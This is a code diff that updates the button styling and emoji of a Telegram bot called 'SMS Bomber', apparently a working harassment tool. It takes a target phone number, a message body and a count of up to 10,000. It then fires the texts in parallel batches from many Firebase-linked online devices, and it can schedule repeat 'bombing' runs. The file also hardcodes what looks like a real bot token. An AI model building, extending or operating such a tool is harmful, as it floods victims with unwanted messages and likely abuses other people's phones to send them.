@@ -1,12 +1,16 @@
 """
- ✨ ꜱᴍꜱ ʙᴏᴍʙᴇʀ ᴠ6.2 — ɴᴇᴏɴ ᴇᴅɪᴛɪᴏɴ ✨
+ ✨ ꜱᴍꜱ ʙᴏᴍʙᴇʀ ᴠ7.0 — ɴᴇᴏɴ ᴇᴅɪᴛɪᴏɴ ✨
 ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 • ᴀᴜᴛᴏ-ᴅɪꜱᴄᴏᴠᴇʀ ᴀʟʟ ᴏɴʟɪɴᴇ ᴅᴇᴠɪᴄᴇꜱ ꜰʀᴏᴍ ᴀʟʟ ꜰɪʀᴇʙᴀꜱᴇꜱ
 • ᴛʀᴜᴇ ᴘᴀʀᴀʟʟᴇʟ ʙᴀᴛᴄʜ ꜱᴇɴᴅɪɴɢ (ꜱᴇᴍᴀᴘʜᴏʀᴇ ɢᴜᴀʀᴅᴇᴅ)
 • ꜱᴄʜᴇᴅᴜʟᴇ ʙᴏᴍʙɪɴɢ — ᴍɪɴᴜᴛᴇꜱ / ʜᴏᴜʀꜱ / ᴅᴀʏꜱ, ᴀᴜᴛᴏ ᴇxᴇᴄᴜᴛɪᴏɴ
 • ᴇxᴀᴄᴛ ꜱᴍꜱ ᴄᴏᴜɴᴛ ᴅᴇʟɪᴠᴇʀʏ + ʀᴇᴀʟ-ᴛɪᴍᴇ ᴛᴇʟᴇᴍᴇᴛʀʏ
-• ᴀɴɪᴍᴀᴛᴇᴅ ᴘʀᴇᴍɪᴜᴍ ᴇᴍᴏᴊɪ + ᴄᴏʟᴏᴜʀ-ᴄᴏᴅᴇᴅ ʙᴜᴛᴛᴏɴꜱ
+• ᴀɴɪᴍᴀᴛᴇᴅ ᴘʀᴇᴍɪᴜᴍ ᴇᴍᴏᴊɪ ᴇᴠᴇʀʏᴡʜᴇʀᴇ
+• ʀᴇᴀʟ ʙᴜᴛᴛᴏɴ ᴄᴏʟᴏᴜʀꜱ (ʙᴏᴛ ᴀᴘɪ 9.4 `style`) + ᴇᴍᴏᴊɪ ʙᴜᴛᴛᴏɴ ɪᴄᴏɴꜱ
 • ꜱᴇʟꜰ-ʜᴇᴀʟɪɴɢ ᴇᴍᴏᴊɪ ꜰᴀʟʟʙᴀᴄᴋ (ɴᴏ ᴍᴏʀᴇ DOCUMENT_INVALID)
+
+REQUIRES  aiogram >= 3.30  ·  Bot API 9.4+
+          button icons need Telegram Premium on the bot owner's account
 ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 """
 
@@ -30,7 +34,7 @@ from aiogram.filters import Command
 from aiogram.fsm.context import FSMContext
 from aiogram.fsm.state import State, StatesGroup
 from aiogram.fsm.storage.memory import MemoryStorage
-from aiogram.types import LinkPreviewOptions
+from aiogram.types import InlineKeyboardMarkup, LinkPreviewOptions
 
 # ════════════════════════════════════════════════════════════
 # LOGGING
@@ -47,24 +51,12 @@ log = logging.getLogger("SMSBomber")
 BOT_TOKEN = "9283457995:AAFIrJXTy_YO3vA9yQ7jDsmxVYm5avozEUc"
 OWNER_ID = 6271039736
 DATA_FILE = "bomber_data.json"
-VERSION = "v6.2"
+VERSION = "v7.0"
 MAX_CONCURRENT = 500
 SEND_BATCH = 50
 MAX_COUNT = 10000
 MAX_FJ = 2
 NO_PREVIEW = LinkPreviewOptions(is_disabled=True)
-
-# ════════════════════════════════════════════════════════════
-# BUTTON COLOURS — unicode squares, kept short on purpose
-# ════════════════════════════════════════════════════════════
-C_GO    = "🟢"
-C_NO    = "🟥"
-C_ADMIN = "🟪"
-C_INFO  = "🟦"
-C_WARN  = "🟨"
-C_NEUT  = "🟫"
-C_LINK  = "🟦"
-C_DEL   = "🗑"
 
 # ════════════════════════════════════════════════════════════
 # SMALL CAPS
@@ -90,11 +82,6 @@ def sc(text: str) -> str:
 def esc(value) -> str:
     """Escape user-supplied text for HTML parse mode."""
     return html.escape(str(value), quote=False)
-
-
-def lbl(color: str, text: str) -> str:
-    """Coloured, small-capped button label."""
-    return f"{color} {sc(text)}"
 
 
 # ════════════════════════════════════════════════════════════
@@ -168,16 +155,71 @@ def pe(key: str) -> str:
     return f'<tg-emoji emoji-id="{eid}">{glyph}</tg-emoji>'
 
 
+def icon_id(key: Optional[str]) -> Optional[str]:
+    """Raw custom-emoji id for a button face icon."""
+    if not key or not USE_PREMIUM_EMOJI:
+        return None
+    return EMOJI.get(key, (None, None))[1]
+
+
 def strip_premium(text: str) -> str:
     """Collapse every <tg-emoji> tag down to its fallback glyph."""
     return _TG_EMOJI_RE.sub(r'\1', text)
 
 
 # ════════════════════════════════════════════════════════════
+# BUTTON SPECS — real colours via Bot API 9.4 `style`
+#   primary = blue · success = green · danger = red
+#   `icon` puts a custom emoji on the button face.
+# ════════════════════════════════════════════════════════════
+P = "primary"
+S = "success"
+D = "danger"
+
+
+def b(text: str, cb: str, style: Optional[str] = None, icon: Optional[str] = None) -> dict:
+    return {"text": sc(text), "cb": cb, "style": style, "icon": icon_id(icon)}
+
+
+def ub(text: str, url: str, style: Optional[str] = None, icon: Optional[str] = None) -> dict:
+    return {"text": sc(text), "url": url, "style": style, "icon": icon_id(icon)}
+
+
+def kb(rows: list) -> InlineKeyboardMarkup:
+    keyboard = []
+    for row in rows:
+        btn_row = []
+        for item in row:
+            btn_row.append(types.InlineKeyboardButton(
+                text=item["text"],
+                callback_data=item.get("cb"),
+                url=item.get("url"),
+                style=item.get("style"),
+                icon_custom_emoji_id=item.get("icon"),
+            ))
+        if btn_row:
+            keyboard.append(btn_row)
+    return InlineKeyboardMarkup(inline_keyboard=keyboard)
+
+
+def chunked(items: list, size: int = 2) -> list:
+    """Split a flat button list into rows of `size`."""
+    return [items[i:i + size] for i in range(0, len(items), size)]
+
+
+def back(cb: str = "home") -> InlineKeyboardMarkup:
+    return kb([[b("ʙᴀᴄᴋ", cb, P, "back")]])
+
+
+def cancel_kb(cb: str = "home") -> InlineKeyboardMarkup:
+    return kb([[b("ᴄᴀɴᴄᴇʟ", cb, D, "cross")]])
+
+
+# ════════════════════════════════════════════════════════════
 # SELF-HEALING SESSION
 #   A retired or wrong emoji-id would otherwise hard-fail every
 #   send. On DOCUMENT_INVALID we disable premium emoji process
-#   wide, strip the tags and retry once.
+#   wide, strip the tags, drop button icons and retry once.
 # ════════════════════════════════════════════════════════════
 class SafeSession(AiohttpSession):
     async def make_request(self, bot, method, timeout=None):
@@ -196,6 +238,15 @@ class SafeSession(AiohttpSession):
                 value = getattr(method, field, None)
                 if isinstance(value, str) and "tg-emoji" in value:
                     patch[field] = strip_premium(value)
+
+            markup = getattr(method, "reply_markup", None)
+            if isinstance(markup, InlineKeyboardMarkup):
+                stripped = [
+                    [cell.model_copy(update={"icon_custom_emoji_id": None}) for cell in row]
+                    for row in markup.inline_keyboard
+                ]
+                patch["reply_markup"] = markup.model_copy(update={"inline_keyboard": stripped})
+
             if not patch:
                 raise
             return await super().make_request(bot, method.model_copy(update=patch), timeout)
@@ -258,13 +309,11 @@ async def send_fj_ui(event, channels: list) -> None:
     body = sc("ᴊᴏɪɴ ᴛʜᴇꜱᴇ ᴄʜᴀɴɴᴇʟꜱ, ᴛʜᴇɴ ʜɪᴛ ᴠᴇʀɪꜰʏ.\n\n")
     rows = []
     for i, ch in enumerate(channels):
-        body += f"🔗 <code>{esc(ch)}</code>\n"
-        rows.append([types.InlineKeyboardButton(
-            text=lbl(C_LINK, f"ᴊᴏɪɴ ᴄʜᴀɴɴᴇʟ {i + 1}"), url=channel_url(ch))])
-    rows.append([types.InlineKeyboardButton(
-        text=lbl(C_GO, "ᴠᴇʀɪꜰʏ ᴍᴇᴍʙᴇʀꜱʜɪᴘ"), callback_data="fj:verify")])
+        body += f"{pe('link')} <code>{esc(ch)}</code>\n"
+        rows.append([ub(f"ᴊᴏɪɴ ᴄʜᴀɴɴᴇʟ {i + 1}", channel_url(ch), P, "link")])
+    rows.append([b("ᴠᴇʀɪꜰʏ ᴍᴇᴍʙᴇʀꜱʜɪᴘ", "fj:verify", S, "check")])
     text = styled_box("ᴍᴀɴᴅᴀᴛᴏʀʏ ꜱᴜʙꜱᴄʀɪᴘᴛɪᴏɴ", body, "lock")
-    markup = types.InlineKeyboardMarkup(inline_keyboard=rows)
+    markup = kb(rows)
     if isinstance(event, types.Message):
         await event.answer(text, reply_markup=markup,
                            parse_mode=ParseMode.HTML, link_preview_options=NO_PREVIEW)
@@ -333,39 +382,6 @@ def is_admin(uid: int, data: dict) -> bool:
 
 def is_banned(uid: int, data: dict) -> bool:
     return uid in data.get("banned", [])
-
-
-# ════════════════════════════════════════════════════════════
-# BUTTON HELPERS
-# ════════════════════════════════════════════════════════════
-def kb(rows: list) -> types.InlineKeyboardMarkup:
-    keyboard = []
-    for row in rows:
-        btn_row = []
-        for item in row:
-            if isinstance(item, tuple):
-                btn_row.append(types.InlineKeyboardButton(text=item[0], callback_data=item[1]))
-            elif isinstance(item, dict):
-                if item.get("url"):
-                    btn_row.append(types.InlineKeyboardButton(text=item["text"], url=item["url"]))
-                else:
-                    btn_row.append(types.InlineKeyboardButton(text=item["text"], callback_data=item["cb"]))
-        if btn_row:
-            keyboard.append(btn_row)
-    return types.InlineKeyboardMarkup(inline_keyboard=keyboard)
-
-
-def chunked(items: list, size: int = 2) -> list:
-    """Split a flat button list into rows of `size`."""
-    return [items[i:i + size] for i in range(0, len(items), size)]
-
-
-def back(cb: str = "home") -> types.InlineKeyboardMarkup:
-    return kb([[lbl(C_NEUT, "ʙᴀᴄᴋ"), cb]])
-
-
-def cancel_kb(cb: str = "home") -> types.InlineKeyboardMarkup:
-    return kb([[("🔴 " + sc("ᴄᴀɴᴄᴇʟ"), cb)]])
 
 
 # ════════════════════════════════════════════════════════════
@@ -511,9 +527,9 @@ async def bomber_worker(bot: Bot, user_id: int, number: str, message: str, count
     total_dev = len(devices)
     await status_msg.edit_text(
         styled_box("ʟᴏᴄᴋᴇᴅ ᴏɴ", (
-            f"📱 {sc('ᴅᴇᴠɪᴄᴇꜱ')}: <b>{total_dev}</b>\n"
-            f"🎯 {sc('ᴄᴏᴜɴᴛ')}: <b>{count}</b>\n"
-            f"📞 {sc('ᴛᴀʀɢᴇᴛ')}: <code>{esc(number)}</code>\n\n"
+            f"{pe('robot')} {sc('ᴅᴇᴠɪᴄᴇꜱ')}: <b>{total_dev}</b>\n"
+            f"{pe('search')} {sc('ᴄᴏᴜɴᴛ')}: <b>{count}</b>\n"
+            f"{pe('mail')} {sc('ᴛᴀʀɢᴇᴛ')}: <code>{esc(number)}</code>\n\n"
             f"<i>{sc('ꜰɪʀɪɴɢ...')}</i>"), "comet"),
         parse_mode=ParseMode.HTML)
 
@@ -548,10 +564,11 @@ async def bomber_worker(bot: Bot, user_id: int, number: str, message: str, count
                 try:
                     await status_msg.edit_text(
                         styled_box("ʙᴏᴍʙɪɴɢ", (
-                            f"📞 <code>{esc(number)}</code>\n"
-                            f"✅ {sc('ꜱᴇɴᴛ')}: <b>{sent}</b>  ❌ {sc('ꜰᴀɪʟᴇᴅ')}: <b>{failed}</b>\n"
-                            f"📊 <code>{bar(done, count)}</code> {pct}%\n"
-                            f"⏱ {int(now - started)}s\n\n"
+                            f"{pe('mail')} <code>{esc(number)}</code>\n"
+                            f"{pe('check')} {sc('ꜱᴇɴᴛ')}: <b>{sent}</b>  "
+                            f"{pe('cross')} {sc('ꜰᴀɪʟᴇᴅ')}: <b>{failed}</b>\n"
+                            f"{pe('chart')} <code>{bar(done, count)}</code> {pct}%\n"
+                            f"{pe('clock')} {int(now - started)}s\n\n"
                             f"<i>{sc('/stop ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "bolt"),
                         parse_mode=ParseMode.HTML)
                 except Exception:
@@ -572,11 +589,11 @@ async def bomber_worker(bot: Bot, user_id: int, number: str, message: str, count
     save(data)
 
     report = (
-        f"📞 <code>{esc(number)}</code>\n"
-        f"✅ {sc('ꜱᴇɴᴛ')}: <b>{sent}</b>\n"
-        f"❌ {sc('ꜰᴀɪʟᴇᴅ')}: <b>{failed}</b>\n"
-        f"📈 {sc('ꜱᴜᴄᴄᴇꜱꜱ')}: <b>{rate}%</b>\n"
-        f"⏱ {sc('ᴛɪᴍᴇ')}: {int(time.time() - started)}s")
+        f"{pe('mail')} <code>{esc(number)}</code>\n"
+        f"{pe('check')} {sc('ꜱᴇɴᴛ')}: <b>{sent}</b>\n"
+        f"{pe('cross')} {sc('ꜰᴀɪʟᴇᴅ')}: <b>{failed}</b>\n"
+        f"{pe('trophy')} {sc('ꜱᴜᴄᴄᴇꜱꜱ')}: <b>{rate}%</b>\n"
+        f"{pe('clock')} {sc('ᴛɪᴍᴇ')}: {int(time.time() - started)}s")
 
     try:
         if stopped:
@@ -659,8 +676,8 @@ async def sched_loop(bot: Bot) -> None:
                         await bot.send_message(
                             uid,
                             styled_box("ꜱᴄʜᴇᴅᴜʟᴇ ꜰɪʀᴇᴅ", (
-                                f"📞 <code>{esc(job['number'])}</code>\n"
-                                f"🔁 {sc('ᴄᴏᴜɴᴛ')}: <b>{job['count']}</b>"), "clock"),
+                                f"{pe('mail')} <code>{esc(job['number'])}</code>\n"
+                                f"{pe('refresh')} {sc('ᴄᴏᴜɴᴛ')}: <b>{job['count']}</b>"), "clock"),
                             parse_mode=ParseMode.HTML)
                     except Exception:
                         pass
@@ -694,35 +711,35 @@ async def stop_scheduler() -> None:
 def home_text(data: dict) -> str:
     pending = len([s for s in data.get("schedules", []) if s.get("status") == "pending"])
     return styled_box("ꜱᴍꜱ ʙᴏᴍʙᴇʀ ɢᴀᴛᴇᴡᴀʏ", (
-        f"💣 {sc('ᴍᴜʟᴛɪ-ᴅᴇᴠɪᴄᴇ ꜱᴛʀɪᴋᴇ ᴇɴɢɪɴᴇ')}\n"
-        f"📡 {sc('ɴᴏᴅᴇꜱ')}: <b>{len(data.get('firebases', []))}</b>  "
-        f"📅 {sc('ᴊᴏʙꜱ')}: <b>{pending}</b>\n\n"
+        f"{pe('comet')} {sc('ᴍᴜʟᴛɪ-ᴅᴇᴠɪᴄᴇ ꜱᴛʀɪᴋᴇ ᴇɴɢɪɴᴇ')}\n"
+        f"{pe('mega')} {sc('ɴᴏᴅᴇꜱ')}: <b>{len(data.get('firebases', []))}</b>  "
+        f"{pe('cal')} {sc('ᴊᴏʙꜱ')}: <b>{pending}</b>\n\n"
         f"<i>{sc('ᴘɪᴄᴋ ᴀɴ ᴀᴄᴛɪᴏɴ ʙᴇʟᴏᴡ · /stop ᴄᴀɴᴄᴇʟꜱ ᴀ ʀᴜɴ')}</i>"), "rocket")
 
 
-def main_menu(uid: int, data: dict) -> types.InlineKeyboardMarkup:
+def main_menu(uid: int, data: dict) -> InlineKeyboardMarkup:
     rows = []
     if is_admin(uid, data):
-        rows.append([(lbl(C_ADMIN, "ᴀᴅᴍɪɴ ᴄᴏɴꜱᴏʟᴇ"), "admin:panel")])
-    rows.append([(lbl(C_GO, "ꜱᴛᴀʀᴛ ʙᴏᴍʙɪɴɢ"), "bomb:start")])
-    rows.append([(lbl(C_INFO, "ᴍʏ ꜱᴛᴀᴛꜱ"), "stats:show"),
-                 (lbl(C_WARN, "ʟɪᴠᴇ ɴᴏᴅᴇꜱ"), "status:show")])
-    rows.append([(lbl(C_NEUT, "ʜᴇʟᴘ"), "help:show")])
+        rows.append([b("ᴀᴅᴍɪɴ ᴄᴏɴꜱᴏʟᴇ", "admin:panel", P, "shield")])
+    rows.append([b("ꜱᴛᴀʀᴛ ʙᴏᴍʙɪɴɢ", "bomb:start", S, "comet")])
+    rows.append([b("ᴍʏ ꜱᴛᴀᴛꜱ", "stats:show", P, "chart"),
+                 b("ʟɪᴠᴇ ɴᴏᴅᴇꜱ", "status:show", P, "search")])
+    rows.append([b("ʜᴇʟᴘ", "help:show", P, "help")])
     return kb(rows)
 
 
-def admin_menu(data: dict) -> types.InlineKeyboardMarkup:
+def admin_menu(data: dict) -> InlineKeyboardMarkup:
     return kb([
-        [("🟩 " + sc("ᴀᴅᴅ ɴᴏᴅᴇ"), "admin:fb_add"),
-         ("🟧 " + sc("ɴᴏᴅᴇ ʟɪꜱᴛ"), "admin:fb_list")],
-        [(lbl(C_ADMIN, "ꜱᴄʜᴇᴅᴜʟᴇ"), "admin:schedule"),
-         (lbl(C_ADMIN, "ᴊᴏʙ ʟɪꜱᴛ"), "admin:schedule_list")],
-        [(lbl(C_INFO, f"ꜰᴏʀᴄᴇ ᴊᴏɪɴ ({len(data.get('force_join', []))}/{MAX_FJ})"), "admin:fj")],
-        [(lbl(C_WARN, "ʟɪᴠᴇ ɴᴏᴅᴇꜱ"), "admin:status"),
-         (lbl(C_WARN, "ɢʟᴏʙᴀʟ ꜱᴛᴀᴛꜱ"), "admin:stats")],
-        [("🟩 " + sc("ᴀᴅᴍɪɴꜱ"), "admin:admins")],
-        [("🔴 " + sc("ʙᴀɴ"), "admin:ban"), (lbl(C_GO, "ᴜɴʙᴀɴ"), "admin:unban")],
-        [(lbl(C_NEUT, "ʙᴀᴄᴋ"), "home")],
+        [b("ᴀᴅᴅ ɴᴏᴅᴇ", "admin:fb_add", S, "plus"),
+         b("ɴᴏᴅᴇ ʟɪꜱᴛ", "admin:fb_list", P, "logs")],
+        [b("ꜱᴄʜᴇᴅᴜʟᴇ", "admin:schedule", P, "cal"),
+         b("ᴊᴏʙ ʟɪꜱᴛ", "admin:schedule_list", P, "hourglass")],
+        [b(f"ꜰᴏʀᴄᴇ ᴊᴏɪɴ ({len(data.get('force_join', []))}/{MAX_FJ})", "admin:fj", P, "lock")],
+        [b("ʟɪᴠᴇ ɴᴏᴅᴇꜱ", "admin:status", P, "search"),
+         b("ɢʟᴏʙᴀʟ ꜱᴛᴀᴛꜱ", "admin:stats", P, "chart")],
+        [b("ᴀᴅᴍɪɴꜱ", "admin:admins", S, "users")],
+        [b("ʙᴀɴ", "admin:ban", D, "ban"), b("ᴜɴʙᴀɴ", "admin:unban", S, "check")],
+        [b("ʙᴀᴄᴋ", "home", P, "back")],
     ])
 
 
@@ -740,7 +757,8 @@ async def cmd_start(msg: types.Message, state: FSMContext) -> None:
     if not await check_fj(msg.bot, uid, data.get("force_join", [])):
         return await send_fj_ui(msg, data.get("force_join", []))
     if is_banned(uid, data):
-        return await msg.answer(sc("🚫 ʏᴏᴜ ᴀʀᴇ ʙᴀɴɴᴇᴅ."))
+        return await msg.answer(f"{pe('ban')} {sc('ʏᴏᴜ ᴀʀᴇ ʙᴀɴɴᴇᴅ.')}",
+                                parse_mode=ParseMode.HTML)
     await msg.answer(home_text(data), reply_markup=main_menu(uid, data),
                      parse_mode=ParseMode.HTML, link_preview_options=NO_PREVIEW)
 
@@ -751,40 +769,46 @@ async def cmd_stop(msg: types.Message) -> None:
         await msg.answer(styled_box("ꜱᴛᴏᴘᴘᴇᴅ", sc("ꜱᴛʀɪᴋᴇ ᴀʙᴏʀᴛᴇᴅ."), "ban"),
                          parse_mode=ParseMode.HTML)
     else:
-        await msg.answer(sc("ℹ️ ɴᴏᴛʜɪɴɢ ɪꜱ ʀᴜɴɴɪɴɢ."))
+        await msg.answer(f"{pe('info')} {sc('ɴᴏᴛʜɪɴɢ ɪꜱ ʀᴜɴɴɪɴɢ.')}",
+                         parse_mode=ParseMode.HTML)
 
 
 @R.message(Command("cancel"))
 async def cmd_cancel(msg: types.Message, state: FSMContext) -> None:
     await state.clear()
-    await msg.answer(sc("🔴 ᴄᴀɴᴄᴇʟʟᴇᴅ. ᴜꜱᴇ /start ᴛᴏ ʀᴇᴛᴜʀɴ."))
+    await msg.answer(f"{pe('cross')} {sc('ᴄᴀɴᴄᴇʟʟᴇᴅ. ᴜꜱᴇ /start ᴛᴏ ʀᴇᴛᴜʀɴ.')}",
+                     parse_mode=ParseMode.HTML)
 
 
 @R.message(Command("premium"))
 async def cmd_premium(msg: types.Message) -> None:
     global USE_PREMIUM_EMOJI
     if not is_admin(msg.from_user.id, load()):
-        return await msg.answer(sc("🚫 ᴀᴅᴍɪɴꜱ ᴏɴʟʏ."))
+        return await msg.answer(f"{pe('ban')} {sc('ᴀᴅᴍɪɴꜱ ᴏɴʟʏ.')}", parse_mode=ParseMode.HTML)
     parts = msg.text.split()
     arg = parts[1].lower() if len(parts) > 1 else "toggle"
     if arg in ("on", "off"):
         USE_PREMIUM_EMOJI = arg == "on"
     else:
         USE_PREMIUM_EMOJI = not USE_PREMIUM_EMOJI
-    await msg.answer(sc(f"ᴀɴɪᴍᴀᴛᴇᴅ ᴇᴍᴏᴊɪ: {'ᴏɴ' if USE_PREMIUM_EMOJI else 'ᴏꜰꜰ'}"))
+    await msg.answer(sc(f"ᴀɴɪᴍᴀᴛᴇᴅ ᴇᴍᴏᴊɪ: {'ᴏɴ' if USE_PREMIUM_EMOJI else 'ᴏꜰꜰ'}"),
+                     parse_mode=ParseMode.HTML)
 
 
 @R.message(Command("emojitest"))
 async def cmd_emojitest(msg: types.Message) -> None:
+    """Walks every id through a real message and a real button face."""
     if not is_admin(msg.from_user.id, load()):
-        return await msg.answer(sc("🚫 ᴀᴅᴍɪɴꜱ ᴏɴʟʏ."))
+        return await msg.answer(f"{pe('ban')} {sc('ᴀᴅᴍɪɴꜱ ᴏɴʟʏ.')}", parse_mode=ParseMode.HTML)
     ok, bad = [], []
     for key, (glyph, eid) in EMOJI.items():
         if not eid:
             continue
         try:
-            await msg.answer(f'<tg-emoji emoji-id="{eid}">{glyph}</tg-emoji> <code>{key}</code>',
-                             parse_mode=ParseMode.HTML)
+            await msg.answer(
+                f'<tg-emoji emoji-id="{eid}">{glyph}</tg-emoji> <code>{key}</code>',
+                reply_markup=kb([[b("ᴛᴇꜱᴛ", "noop", P, key)]]),
+                parse_mode=ParseMode.HTML)
             ok.append(key)
         except TelegramBadRequest:
             bad.append(key)
@@ -792,14 +816,19 @@ async def cmd_emojitest(msg: types.Message) -> None:
     await msg.answer(sc(f"ᴏᴋ: {len(ok)} · ʙᴀᴅ: {len(bad)}") + tail, parse_mode=ParseMode.HTML)
 
 
+@R.callback_query(F.data == "noop")
+async def cb_noop(cq: types.CallbackQuery) -> None:
+    await cq.answer(sc("ᴛᴇꜱᴛ"))
+
+
 @R.callback_query(F.data == "fj:verify")
 async def cb_fj_verify(cq: types.CallbackQuery, state: FSMContext) -> None:
     channels = load().get("force_join", [])
     if await check_fj(cq.bot, cq.from_user.id, channels):
-        await cq.answer(sc("✅ ᴠᴇʀɪꜰɪᴇᴅ"))
+        await cq.answer("✅ ᴠᴇʀɪꜰɪᴇᴅ")
         await cb_home(cq, state)
     else:
-        await cq.answer(sc("❌ ɴᴏᴛ ᴊᴏɪɴᴇᴅ ʏᴇᴛ."), show_alert=True)
+        await cq.answer("❌ ɴᴏᴛ ᴊᴏɪɴᴇᴅ ʏᴇᴛ.", show_alert=True)
 
 
 @R.callback_query(F.data == "home")
@@ -824,9 +853,9 @@ async def cb_help(cq: types.CallbackQuery) -> None:
             f"3️⃣ {sc('ꜱᴇɴᴅ ᴛʜᴇ ꜱᴍꜱ ʙᴏᴅʏ')}\n"
             f"4️⃣ {sc('ꜱᴇɴᴅ ᴛʜᴇ ᴄᴏᴜɴᴛ')}\n"
             f"5️⃣ {sc('ᴄᴏɴꜰɪʀᴍ ᴀɴᴅ ʟᴀᴜɴᴄʜ')}\n\n"
-            f"⚡ {sc('ꜱᴇɴᴅꜱ ꜱᴘʀᴇᴀᴅ ᴏᴠᴇʀ ᴇᴠᴇʀʏ ᴏɴʟɪɴᴇ ꜱɪᴍ')}\n"
-            f"📅 {sc('ᴜꜱᴇ ᴛʜᴇ ꜱᴄʜᴇᴅᴜʟᴇʀ ꜰᴏʀ ᴅᴇʟᴀʏᴇᴅ ʀᴜɴꜱ')}\n"
-            f"⏹ {sc('/stop ᴄᴀɴᴄᴇʟꜱ ɪɴꜱᴛᴀɴᴛʟʏ')}"), "info"),
+            f"{pe('bolt')} {sc('ꜱᴇɴᴅꜱ ꜱᴘʀᴇᴀᴅ ᴏᴠᴇʀ ᴇᴠᴇʀʏ ᴏɴʟɪɴᴇ ꜱɪᴍ')}\n"
+            f"{pe('cal')} {sc('ᴜꜱᴇ ᴛʜᴇ ꜱᴄʜᴇᴅᴜʟᴇʀ ꜰᴏʀ ᴅᴇʟᴀʏᴇᴅ ʀᴜɴꜱ')}\n"
+            f"{pe('ban')} {sc('/stop ᴄᴀɴᴄᴇʟꜱ ɪɴꜱᴛᴀɴᴛʟʏ')}"), "info"),
         reply_markup=back(), parse_mode=ParseMode.HTML)
 
 
@@ -838,11 +867,11 @@ async def cb_bomb_start(cq: types.CallbackQuery, state: FSMContext) -> None:
     if not await check_fj(cq.bot, uid, data.get("force_join", [])):
         return await send_fj_ui(cq, data.get("force_join", []))
     if not data.get("firebases"):
-        return await cq.answer(sc("❌ ɴᴏ ɴᴏᴅᴇꜱ ᴄᴏɴꜰɪɢᴜʀᴇᴅ."), show_alert=True)
+        return await cq.answer("❌ ɴᴏ ɴᴏᴅᴇꜱ ᴄᴏɴꜰɪɢᴜʀᴇᴅ.", show_alert=True)
     await state.set_state(Form.bomb_number)
     await cq.message.edit_text(
         styled_box("ꜱᴛᴇᴘ 1/3 · ᴛᴀʀɢᴇᴛ", (
-            f"📞 {sc('ꜱᴇɴᴅ ᴛʜᴇ ᴘʜᴏɴᴇ ɴᴜᴍʙᴇʀ')}\n\n"
+            f"{pe('mail')} {sc('ꜱᴇɴᴅ ᴛʜᴇ ᴘʜᴏɴᴇ ɴᴜᴍʙᴇʀ')}\n\n"
             f"{sc('ꜰᴏʀᴍᴀᴛ')}: <code>+919876543210</code>\n\n"
             f"<i>{sc('/cancel ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "mail"),
         reply_markup=cancel_kb(), parse_mode=ParseMode.HTML)
@@ -852,11 +881,12 @@ async def cb_bomb_start(cq: types.CallbackQuery, state: FSMContext) -> None:
 async def bomb_number(msg: types.Message, state: FSMContext) -> None:
     number = msg.text.strip()
     if not re.fullmatch(r'\+?[0-9]{8,15}', number):
-        return await msg.answer(sc("❌ ɪɴᴠᴀʟɪᴅ ɴᴜᴍʙᴇʀ. ᴛʀʏ +919876543210"))
+        return await msg.answer(f"{pe('cross')} {sc('ɪɴᴠᴀʟɪᴅ ɴᴜᴍʙᴇʀ. ᴛʀʏ +919876543210')}",
+                                parse_mode=ParseMode.HTML)
     await state.update_data(number=number)
     await state.set_state(Form.bomb_message)
     await msg.answer(styled_box("ꜱᴛᴇᴘ 2/3 · ᴍᴇꜱꜱᴀɢᴇ", (
-        f"💬 {sc('ꜱᴇɴᴅ ᴛʜᴇ ꜱᴍꜱ ʙᴏᴅʏ')}\n\n"
+        f"{pe('doc')} {sc('ꜱᴇɴᴅ ᴛʜᴇ ꜱᴍꜱ ʙᴏᴅʏ')}\n\n"
         f"<i>{sc('/cancel ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "sparkle"),
         reply_markup=cancel_kb(), parse_mode=ParseMode.HTML)
 
@@ -864,11 +894,12 @@ async def bomb_number(msg: types.Message, state: FSMContext) -> None:
 @R.message(Form.bomb_message)
 async def bomb_message(msg: types.Message, state: FSMContext) -> None:
     if not msg.text or not msg.text.strip():
-        return await msg.answer(sc("❌ ᴍᴇꜱꜱᴀɢᴇ ᴄᴀɴ'ᴛ ʙᴇ ᴇᴍᴘᴛʏ."))
+        return await msg.answer(f"{pe('cross')} {sc('ᴍᴇꜱꜱᴀɢᴇ ᴄᴀɴ’ᴛ ʙᴇ ᴇᴍᴘᴛʏ.')}",
+                                parse_mode=ParseMode.HTML)
     await state.update_data(message=msg.text.strip())
     await state.set_state(Form.bomb_count)
     await msg.answer(styled_box("ꜱᴛᴇᴘ 3/3 · ᴄᴏᴜɴᴛ", (
-        f"🔁 {sc('ʜᴏᴡ ᴍᴀɴʏ ꜱᴍꜱ?')}\n"
+        f"{pe('refresh')} {sc('ʜᴏᴡ ᴍᴀɴʏ ꜱᴍꜱ?')}\n"
         f"{sc('ᴍᴀx')}: <b>{MAX_COUNT}</b>\n\n"
         f"<i>{sc('/cancel ᴛᴏ ᴀʙᴏʀᴛ')}</i>"), "bolt"),
         reply_markup=cancel_kb(), parse_mode=ParseMode.HTML)
@@ -879,20 +910,22 @@ async def bomb_count(msg: types.Message, state: FSMContext) -> None:
     try:
         count = int(msg.text.strip())
     except Exception:
-        return await msg.answer(sc("❌ ᴇɴᴛᴇʀ ᴀ ᴠᴀʟɪᴅ ɴᴜᴍʙᴇʀ."))
+        return await msg.answer(f"{pe('cross')} {sc('ᴇɴᴛᴇʀ ᴀ ᴠᴀʟɪᴅ ɴᴜᴍʙᴇʀ.')}",
+                                parse_mode=ParseMode.HTML)
     if not 1 <= count <= MAX_COUNT:
-        return await msg.answer(sc(f"❌ ʀᴀɴɢᴇ ɪꜱ 1–{MAX_COUNT}."))
+        return await msg.answer(f"{pe('cross')} {sc(f'ʀᴀɴɢᴇ ɪꜱ 1–{MAX_COUNT}.')}",
+                                parse_mode=ParseMode.HTML)
 
     data = await state.get_data()
     await state.update_data(count=count)
     await msg.answer(
         styled_box("ᴄᴏɴꜰɪʀᴍ", (
-            f"📞 <code>{esc(data.get('number'))}</code>\n"
-            f"💬 <code>{esc(data.get('message', '')[:40])}</code>\n"
-            f"🔁 <b>{count}</b>\n\n"
+            f"{pe('mail')} <code>{esc(data.get('number'))}</code>\n"
+            f"{pe('doc')} <code>{esc(data.get('message', '')[:40])}</code>\n"
+            f"{pe('refresh')} <b>{count}</b>\n\n"
             f"<b>{sc('ʟᴀᴜɴᴄʜ?')}</b>"), "rocket"),
